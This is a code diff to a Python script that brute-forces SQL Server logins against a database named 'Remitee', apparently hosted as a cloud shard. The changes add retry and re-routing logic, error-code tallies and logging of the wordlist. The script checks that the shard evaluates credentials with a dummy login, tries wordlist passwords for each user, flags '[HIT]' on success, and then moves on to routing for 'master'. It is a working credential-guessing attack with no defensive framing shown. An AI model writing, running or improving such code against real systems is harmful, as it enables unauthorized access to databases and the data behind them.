@@ -351,47 +351,54 @@ def main():
         log("===END==="); return
     rhost, rport = g["host"], g["port"]
     log("[routing:remitee]", rhost, rport)
-    ctl2 = tds_login(rhost, rport, "zz9q_nosuch", "zz9qWrong9!", "Remitee", timeout=10)
-    log("[control:shard]", json.dumps({k: ctl2.get(k) for k in ("ack", "errs", "exc")}, ensure_ascii=False)[:400])
-    if first_code(ctl2) != 18456:
-        # stale routing: refresh once
-        g2 = get_routing("Remitee"); 
-        if g2.get("host") and (g2["host"], g2["port"]) != (rhost, rport):
+    ctl2 = None
+    for i in range(6):
+        ctl2 = tds_login(rhost, rport, "zz9q_nosuch", "zz9qWrong9!", "Remitee", timeout=12)
+        log("[control:shard:%d]" % i, json.dumps({k: ctl2.get(k) for k in ("ack", "errs", "exc")}, ensure_ascii=False)[:300])
+        if first_code(ctl2) == 18456:
+            break
+        time.sleep(1.5 + i)
+        g2 = get_routing("Remitee")
+        if g2.get("host"):
             rhost, rport = g2["host"], g2["port"]
             log("[routing:remitee:retry]", rhost, rport)
-            ctl2 = tds_login(rhost, rport, "zz9q_nosuch", "zz9qWrong9!", "Remitee", timeout=10)
-            log("[control:shard2]", json.dumps({k: ctl2.get(k) for k in ("ack", "errs", "exc")}, ensure_ascii=False)[:400])
     if first_code(ctl2) != 18456:
         log("[verdict] shard does not evaluate credentials -> abort"); log("===END==="); return
 
     words = build()
     log("[wordlist]", len(words), "candidates; users", USERS, "cap/user", PER_USER)
-    attempts = 0; got = None; refreshes = 0
+    attempts = 0; got = None; refreshes = 0; tally = {}
     for u in USERS:
         if got: break
         for p in words[:PER_USER]:
             if attempts >= MAX_ATTEMPTS: break
             attempts += 1
-            r = tds_login(rhost, rport, u, p, "Remitee", timeout=5)
-            if r.get("exc") or first_code(r) in (40613,):
+            r = tds_login(rhost, rport, u, p, "Remitee", timeout=6)
+            tries = 0
+            while (r.get("exc") or first_code(r) == 40613) and tries < 3:
+                tries += 1
                 refreshes += 1
-                g3 = get_routing("Remitee")
-                if g3.get("host"):
-                    rhost, rport = g3["host"], g3["port"]
-                    log("[refresh]", refreshes, rhost, rport)
-                    r = tds_login(rhost, rport, u, p, "Remitee", timeout=6)
+                if tries == 1:
+                    g3 = get_routing("Remitee")
+                    if g3.get("host"):
+                        rhost, rport = g3["host"], g3["port"]
+                        log("[refresh]", refreshes, rhost, rport)
+                time.sleep(0.4 * tries)
+                r = tds_login(rhost, rport, u, p, "Remitee", timeout=6)
             if r.get("exc"):
-                log("[exc]", u, p[:18], r["exc"][:90]); time.sleep(0.3); continue
+                log("[exc]", u, p[:18], r["exc"][:90]); time.sleep(0.2); continue
             if r.get("ack") and not any(k == "ERROR" for k, c, m in (r.get("errs") or [])):
                 log("[HIT]", u, repr(p), "rawlen=%s" % r.get("rawlen"))
                 got = (u, p); break
             c = first_code(r)
+            tally[c] = tally.get(c, 0) + 1
             if c not in (18456,):
                 log("[odd]", u, p[:20], c, json.dumps(r.get("errs"), ensure_ascii=False)[:160])
             if attempts % 100 == 0:
                 log("[progress]", attempts, u, "%.0fs" % (time.time() - t0))
     log("[summary]", json.dumps({"attempts": attempts, "hit": got, "refreshes": refreshes,
-                                 "elapsed_s": round(time.time() - t0, 1)}))
+                                 "tally": tally, "elapsed_s": round(time.time() - t0, 1)}))
+    log("[wordlist-used]", json.dumps(words[:PER_USER]))
     if not got:
         log("[verdict] all 18456 -> password not in wordlist"); log("===END==="); return
     gm = get_routing("master")
